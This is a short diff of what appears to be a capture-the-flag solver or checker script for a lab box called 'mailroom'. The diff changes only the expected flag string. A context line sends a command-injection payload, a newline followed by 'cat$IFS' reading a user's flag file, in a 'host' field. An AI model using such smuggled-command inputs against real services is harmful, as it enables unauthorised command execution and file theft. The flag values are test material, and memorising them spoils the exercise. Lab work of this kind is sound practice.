@@ -61,7 +61,7 @@ def main():
     with request("/inspect", host="staff.mailroom.htb", data={"host": "127.0.0.1\ncat$IFS/home/matthew/user.txt"}, opener=opener) as resp:
         assert resp.status == 200
         body = resp.read().decode("utf-8")
-        assert "flag{mailroom_user_matthew_8f3a1c2d}" in body
+        assert "TTP{mailroom_user_matthew_8f3a1c2d}" in body
     print("[PASS] Staff inspect & user flag verified")
 
 
